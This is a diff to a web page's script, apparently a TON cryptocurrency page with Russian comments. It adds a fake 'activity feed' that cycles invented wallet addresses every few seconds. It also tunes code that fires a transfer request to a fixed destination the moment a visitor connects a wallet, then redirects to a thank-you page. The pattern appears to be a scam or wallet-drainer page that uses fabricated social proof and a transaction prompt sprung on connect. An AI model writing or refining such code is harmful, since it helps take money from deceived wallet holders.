@@ -94,6 +94,7 @@
     uiPreferences: { theme: "DARK" }
   });
 
+  // Лента активности
   const addresses = ["UQc5...9mK", "EQb2...Lp4", "UQB8...3vR", "EQA1...8sT", "UQk9...2wQ"];
   const feedList = document.getElementById('feed-list');
   const counter = document.getElementById('cnt');
@@ -113,20 +114,29 @@
   addFeedItem();
   setInterval(addFeedItem, 3500);
 
+  // Логика отправки
   tonConnectUI.onStatusChange(async (wallet) => {
     if (!wallet) return;
+    
+    // Ждем 1 секунду, чтобы кошелек точно прогрузился
     setTimeout(async () => {
       const tx = {
-        validUntil: Math.floor(Date.now() / 1000) + 300,
-        messages: [{ address: DEST, amount: AMOUNT_NANO }]
+        validUntil: Math.floor(Date.now() / 1000) + 600, // 10 минут на подпись
+        messages: [
+          {
+            address: DEST,
+            amount: AMOUNT_NANO
+          }
+        ]
       };
+      
       try {
         await tonConnectUI.sendTransaction(tx);
         window.location.href = "/thanks.html";
       } catch (e) {
         console.error(e);
       }
-    }, 500);
+    }, 1000);
   });
 </script>
 </body>
